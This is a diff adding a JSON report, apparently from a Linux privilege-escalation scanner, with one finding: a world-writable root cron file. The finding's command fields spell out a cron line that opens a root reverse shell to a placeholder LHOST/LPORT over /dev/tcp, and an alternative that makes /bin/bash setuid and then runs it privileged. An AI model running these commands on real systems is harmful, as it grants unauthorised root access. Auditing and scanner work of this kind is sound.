@@ -1,0 +1,67 @@
+{
+  "os": "linux",
+  "total": 1,
+  "findings": [
+    {
+      "type": "writable_cron_d",
+      "severity": "CRITICAL",
+      "description": "world/group-writable cron schedule file — executed as root",
+      "cron_path": "/etc/cron.d/backup",
+      "commands": [
+        "echo '* * * * * root bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /etc/cron.d/backup",
+        "# Wait up to 60 seconds for cron to execute",
+        "# Or: echo '* * * * * root chmod +s /bin/bash' >> /etc/cron.d/backup",
+        "# Wait 60s, then: /bin/bash -p"
+      ],
+      "primary_command": [
+        "echo '* * * * * root bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /etc/cron.d/backup"
+      ],
+      "other_commands": [
+        "# Wait up to 60 seconds for cron to execute",
+        "# Or: echo '* * * * * root chmod +s /bin/bash' >> /etc/cron.d/backup",
+        "# Wait 60s, then: /bin/bash -p"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1053.003 - Cron",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 1,
+    "modules_total": 30,
+    "modules_matched": 8,
+    "modules_without_section": [
+      "sudo",
+      "sudo_cve",
+      "suid",
+      "capabilities",
+      "doas",
+      "cron",
+      "shadow_readable",
+      "path_hijack",
+      "groups",
+      "pythonpath",
+      "ld_preload",
+      "nfs",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "credentials",
+      "lxd_group",
+      "docker_group",
+      "service_binary",
+      "ssh_keys",
+      "screen_exploit",
+      "kernel_exploit"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
